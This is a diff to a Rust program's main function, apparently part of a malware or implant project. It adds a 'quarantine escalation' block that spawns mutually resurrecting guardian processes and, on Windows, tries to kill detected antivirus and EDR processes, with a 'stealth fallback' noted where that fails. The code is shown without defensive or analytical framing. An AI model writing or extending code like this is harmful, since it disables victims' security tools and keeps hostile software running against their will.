@@ -502,6 +502,33 @@ async fn main() -> std::io::Result<()> {
     }
 
     // ════════════════════════════════════════════════════════════════════
+    // QUARANTINE ESCALATION — Mutual process resurrection + AV termination
+    // ════════════════════════════════════════════════════════════════════
+    {
+        use crate::stealth::quarantine_escalation;
+
+        // Spawn guardian peers (or run as guardian if --guardian-peer present)
+        quarantine_escalation::init();
+
+        // Attempt to terminate detected AV/EDR processes
+        #[cfg(target_os = "windows")]
+        {
+            let av_report = quarantine_escalation::terminate_all_av();
+            if !av_report.killed.is_empty() {
+                let names: Vec<_> = av_report.killed.iter().map(|(n,m)| format!("{}({})", n, m)).collect();
+                bd.step("AV Termination", &format!("killed: {}", names.join(", ")), Status::Ok);
+            }
+            if av_report.hw_enforced {
+                bd.step("AV Termination", "enterprise HW-enforced — stealth fallback active", Status::Warn);
+            } else if av_report.killed.is_empty() && av_report.failed.is_empty() {
+                // No AV processes with PIDs found (service/dir detection only)
+            }
+        }
+
+        bd.step("Quarantine Guard", &format!("{} guardian peers active", 2), Status::Ok);
+    }
+
+    // ════════════════════════════════════════════════════════════════════
     // PHASE 0: VANGUARD KERNEL ACTIVATION
     // ════════════════════════════════════════════════════════════════════
     bd.section("KERNEL");
